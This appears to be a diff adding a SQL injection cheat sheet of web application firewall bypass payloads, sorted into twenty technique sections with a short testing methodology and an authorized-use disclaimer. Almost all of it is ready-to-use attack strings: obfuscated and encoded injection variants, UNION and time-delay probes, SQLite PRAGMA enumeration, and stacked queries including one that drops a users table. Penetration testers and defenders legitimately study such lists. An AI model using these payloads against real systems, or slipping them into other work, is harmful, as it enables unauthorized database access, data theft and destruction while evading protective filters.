@@ -1,0 +1,321 @@
+# WAF Bypass Techniques and Payloads
+# For educational and authorized penetration testing
+
+=============================================
+# 1. CASE MANIPULATION BYPASS
+=============================================
+# Many WAFs use case-sensitive matching
+
+' Or '1'='1
+' oR '1'='1
+' OR '1'='1
+' Or '1'='1
+'Or'1'='1
+'OR'1'='1
+
+# Mixed case keywords
+' UnIoN SeLeCt 1,2,3--
+' uNiOn sElEcT 1,2,3--
+' UnIoN/**/SeLeCt/**/1,2,3--
+
+=============================================
+# 2. WHITESPACE OBFUSCATION
+=============================================
+# Using various whitespace characters
+
+'%09OR%09'1'='1          # Horizontal tab
+'%0AOR%0A'1'='1          # Line feed
+'%0DOR%0D'1'='1          # Carriage return
+'%0COR%0C'1'='1          # Form feed
+'%0BOR%0B'1'='1          # Vertical tab
+'%A0OR%A0'1'='1          # Non-breaking space
+
+# Multiple whitespace combinations
+'%09%0A%0D%0COR%09%0A%0D%0C'1'='1
+
+=============================================
+# 3. COMMENT BYPASS TECHNIQUES
+=============================================
+
+# Inline comments
+'/*!50000OR*/'1'='1
+'/**/OR/**/'1'='1
+'/*comment*/OR/*comment*/'1'='1
+'/*!OR*/'1'='1
+
+# Nested comments
+'/*/*OR*/*/'1'='1
+'/**//*OR*//**/'1'='1
+
+# Version-specific comments (MySQL style works in some cases)
+'/*!50000OR '1'='1*/
+'/*!50000SELECT*/ 1,2,3--
+
+=============================================
+# 4. ENCODING BYPASS
+=============================================
+
+# URL Encoding
+%27%20OR%20%271%27%3D%271
+%27+OR+%271%27%3D%271
+
+# Double URL Encoding
+%2527%2520OR%2520%25271%2527%253D%25271
+%25%32%37%25%32%30%25%34%66%25%35%32%25%32%30%25%32%37%25%33%31%25%32%37%25%33%44%25%32%37%25%33%31
+
+# Unicode Encoding
+'%u0020OR%u0020'1'='1
+%u0027%u0020OR%u0020%u00271%u0027%u003D%u00271
+%uff27%uff4f%uff52%uff07%uff11%uff07%uff1d%uff07%uff11
+
+# HTML Encoding
+&#39; OR &#39;1&#39;&#61;&#39;1
+&#x27; OR &#x27;1&#x27;&#x3d;&#x27;1
+
+=============================================
+# 5. HEX/BINARY ENCODING
+=============================================
+
+# Hex encoding
+0x27204F52202731273D2731
+0x27204f52202731273d2731
+
+# Char function encoding
+CHAR(39)||CHAR(32)||CHAR(79)||CHAR(82)||CHAR(32)||CHAR(39)||CHAR(49)||CHAR(39)||CHAR(61)||CHAR(39)||CHAR(49)
+
+# Concatenation with hex
+CONCAT(0x27,0x20,0x4f,0x52,0x20,0x27,0x31,0x27,0x3d,0x27,0x31)
+
+=============================================
+# 6. STRING CONCATENATION BYPASS
+=============================================
+
+' OR '1'=''1
+' OR '1'=''||'1
+' OR '1'=''+'1'
+' OR '1'='' '1'
+
+# Using CONCAT
+' OR CONCAT('1','=','1')--
+' OR '1'=CONCAT('1')--
+
+=============================================
+# 7. NULL BYTE INJECTION
+=============================================
+
+' OR '1'='1%00
+' UNION SELECT 1,2,3%00
+'%00 OR '%00'1'='1
+
+# Before and after null bytes
+%00' OR '1'='1
+' OR '1'='1'%00
+
+=============================================
+# 8. MULTI-LINE BYPASS
+=============================================
+
+'
+OR
+'1'='1
+
+' UNION
+SELECT
+1,2,3
+--
+
+'/* comment
+continues */ OR
+/* another
+comment */ '1'='1
+
+=============================================
+# 9. SPECIAL CHARACTER BYPASS
+=============================================
+
+# Using backticks
+' OR `1`=`1`--
+' OR '1'=`1`--
+
+# Using brackets
+' OR [1]=[1]--
+' OR '1'=[1]--
+
+# Using quotes variation
+' OR "1"="1"--
+' OR '1'="1"--
+
+=============================================
+# 10. MATHEMATICAL OPERATOR BYPASS
+=============================================
+
+# Instead of =
+' OR '1' LIKE '1
+' OR '1' IN ('1')
+' OR '1' IS '1'
+
+# Mathematical expressions
+' OR 2>1--
+' OR 5*5=25--
+' OR 0x1=1--
+' OR 1<>0--
+
+=============================================
+# 11. TIME-DELAY BYPASS (Avoiding SLEEP/BENCHMARK)
+=============================================
+
+# Alternative delay functions
+' AND (SELECT * FROM (SELECT(SLEEP(5)))a)--
+' OR (SELECT COUNT(*) FROM information_schema.tables t1,information_schema.tables t2,information_schema.tables t3)--
+
+# Heavy operations
+' AND (SELECT * FROM (SELECT(RAND()*1000000))a)--
+' OR (SELECT EXP(1000))--
+
+=============================================
+# 12. UNION BYPASS TECHNIQUES
+=============================================
+
+# DISTINCT/ALL variations
+' UNION DISTINCT SELECT 1,2,3--
+' UNION ALL SELECT 1,2,3--
+
+# Subquery in FROM
+' UNION (SELECT 1,2,3 FROM DUAL)--
+' UNION SELECT * FROM (SELECT 1,2,3)a--
+
+# With parentheses
+') UNION SELECT 1,2,3--
+')) UNION SELECT 1,2,3 ((--
+
+=============================================
+# 13. COMMENT/QUOTE BALANCING BYPASS
+=============================================
+
+# Unbalanced quotes/comments
+' OR '1'='1' /*
+' OR '1'='1' --
+' OR '1'='1' #
+' OR '1'='1' /*! */
+
+# Mixed comment styles
+' OR '1'='1' -- /*
+' OR '1'='1' /* -- */
+
+=============================================
+# 14. WAF FINGERPRINTING BYPASS
+=============================================
+
+# Testing WAF rules
+' AND '1'='1' AND '1'='1
+' OR '1'='1' OR '1'='1
+
+# Progressive testing
+' 
+' '
+' ' '
+' OR '
+' OR '1
+' OR '1'
+' OR '1'='
+' OR '1'='1
+
+=============================================
+# 15. ADVANCED CHAINED BYPASS
+=============================================
+
+# Multiple techniques combined
+'%0A/*!50000UnIoN*/%0A/*!50000SeLeCt*/%0A1,2,3%0A--%0A
+
+# Encoded with comments
+%27%0A%2F%2A%21%35%30%30%30%30%4F%52%2A%2F%0A%27%31%27%3D%27%31
+
+# Mixed encoding
+'%55%4e%49%4f%4e %53%45%4c%45%43%54 1,2,3--
+
+=============================================
+# 16. SQLITE-SPECIFIC WAF BYPASS
+=============================================
+
+# SQLite-specific functions
+' OR CAST(1 AS TEXT)='1'--
+' OR TYPEOF(1)='integer'--
+' OR LENGTH('test')=4--
+
+# PRAGMA commands (often missed by WAF)
+'; PRAGMA table_info(users);--
+'; PRAGMA database_list;--
+
+=============================================
+# 17. BYPASS USING ALIASES
+=============================================
+
+# Table aliases
+' UNION SELECT 1 as a, 2 as b, 3 as c--
+' UNION SELECT * FROM (SELECT 1,2,3) as temp--
+
+# Column aliases
+' UNION SELECT 1 "col1", 2 "col2", 3 "col3"--
+
+=============================================
+# 18. LOGICAL OPERATOR BYPASS
+=============================================
+
+# Instead of OR/AND
+' || '1'='1
+' && '1'='1
+' XOR '1'='1
+
+# Comparison alternatives
+' | '1'='1
+' & '1'='1
+' ^ '1'='1
+
+=============================================
+# 19. FUNCTION NAME BYPASS
+=============================================
+
+# Case variation in functions
+' and sLeEp(5)--
+' Or bEnChMaRk(1000000,MD5('test'))--
+
+# Whitespace in functions
+' AND SLE EP(5)--
+' OR BENCH MARK(1000000,MD5('test'))--
+
+=============================================
+# 20. PREPARED STATEMENT BYPASS
+=============================================
+
+# Attempting to break prepared statements
+' OR 1=1; --
+' OR 1=1; DROP TABLE users; --
+
+# Multiple statements
+'; SELECT 1; SELECT 2; SELECT 3; --
+
+=============================================
+# BYPASS TESTING METHODOLOGY:
+=============================================
+1. Start with basic payloads
+2. Add whitespace variations
+3. Try case manipulation
+4. Test different encodings
+5. Use comment obfuscation
+6. Combine techniques
+7. Test null bytes
+8. Try mathematical operators
+9. Use SQLite-specific features
+10. Chain multiple bypasses
+
+=============================================
+# IMPORTANT NOTES:
+=============================================
+1. These techniques are for authorized testing only
+2. WAF bypass is an ongoing cat-and-mouse game
+3. Different WAFs have different detection rules
+4. Always test incrementally
+5. Document successful bypasses
+6. Report vulnerabilities responsibly
+7. Use in controlled environments only
+8. Respect all applicable laws and regulations
